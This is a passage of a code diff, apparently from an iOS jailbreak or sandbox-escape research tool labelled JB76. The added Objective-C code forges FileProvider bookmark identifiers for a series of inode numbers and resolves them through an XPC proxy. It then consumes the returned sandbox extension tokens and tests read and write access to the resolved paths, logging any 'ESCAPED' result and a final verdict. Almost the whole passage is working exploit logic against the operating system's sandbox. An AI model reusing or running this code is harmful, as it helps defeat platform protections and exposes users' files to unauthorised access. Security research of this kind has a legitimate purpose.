+                NSString *fpS = fpR ? [[NSString alloc] initWithData:fpR encoding:NSUTF8StringEncoding] : nil;
+                NSArray *fpParts = fpS ? [fpS componentsSeparatedByString:@"/"] : @[];
+                NSString *fBlob = (fpParts.count >= 2) ? fpParts[1] : @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==";
+
+                unsigned long long testInodes[] = {2, 3, 4, 5, 10, 50, 100};
+                for (int ti = 0; ti < 7 && !isr_stopped(); ti++) {
+                    unsigned long long tino = testInodes[ti];
+                    NSString *fidFPID = [NSString stringWithFormat:@"fp:/%@/com.apple.FileProvider.LocalStorage//fid=%llu", fBlob, tino];
+                    NSData *fidBM = jb76_rebuild_key(carrierBM, 0x2070, [fidFPID dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+                    if (!fidBM) continue;
+                    __block NSData *scF = nil;
+                    __block NSString *urlF = nil;
+                    __block NSString *errF = nil;
+                    dispatch_semaphore_t semF = dispatch_semaphore_create(0);
+                    [proxy resolveBookmarkData:fidBM completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                        id wo = (id)w;
+                        if (wo) {
+                            @try { scF = [wo valueForKey:@"scope"]; urlF = [[wo valueForKey:@"url"] path]; }
+                            @catch (NSException *ex) { errF = ex.reason; }
+                        }
+                        if (error) errF = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                        dispatch_semaphore_signal(semF);
+                    }];
+                    BOOL tF = dispatch_semaphore_wait(semF, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+                    if (tF) {
+                        log([NSString stringWithFormat:@"JB76: EE4 fid=%llu -> TIMEOUT", tino]);
+                        continue;
+                    }
+                    log([NSString stringWithFormat:@"JB76: EE4 fid=%llu resolved=%@ scope=%luB err=%@",
+                         tino, urlF ?: @"nil", (unsigned long)scF.length, errF ?: @"none"]);
+                    if (scF.length && urlF) {
+                        NSString *clsF = jb76_token_class(scF);
+                        NSMutableData *szF = [scF mutableCopy];
+                        char nul = 0;
+                        [szF appendBytes:&nul length:1];
+                        int64_t hF = sandbox_extension_consume((const char *)szF.bytes);
+                        BOOL rF = (access(urlF.fileSystemRepresentation, R_OK) == 0);
+                        BOOL wF = (access(urlF.fileSystemRepresentation, W_OK) == 0);
+                        log([NSString stringWithFormat:@"JB76: EE4 fid=%llu token=%@ handle=%lld r=%d w=%d path=%@",
+                             tino, clsF, hF, rF, wF, urlF]);
+                        if (rF) {
+                            any_escape = YES;
+                            log([NSString stringWithFormat:@"JB76: EE4 >>> ESCAPED via fid=%llu -> %@", tino, urlF]);
+                        }
+                    }
+                }
+            }
+        }
+        results[@"ee4_resolved"] = @(ee4_resolved);
+
+        NSString *verdict;
+        if (any_escape) {
+            verdict = [NSString stringWithFormat:@"ESCAPED_ee1_%d_ee2_%d_ee3_%d_ee4_%d", ee1_grants, ee2_grants, ee3_grants, ee4_resolved];
+        } else if (any_grant) {
+            verdict = [NSString stringWithFormat:@"GRANT_ee1_%d_ee2_%d_ee3_%d", ee1_grants, ee2_grants, ee3_grants];
+        } else if (xpc_ok) {
+            verdict = [NSString stringWithFormat:@"XPC_OK_no_escape_ee2_%d_ee3_%d_ee4_%d", ee2_grants, ee3_grants, ee4_resolved];
+        } else {
+            verdict = @"XPC_FAIL";
+        }
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB76: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB76-escape-checkpoint.json", results);
         done(results);
     });
 }
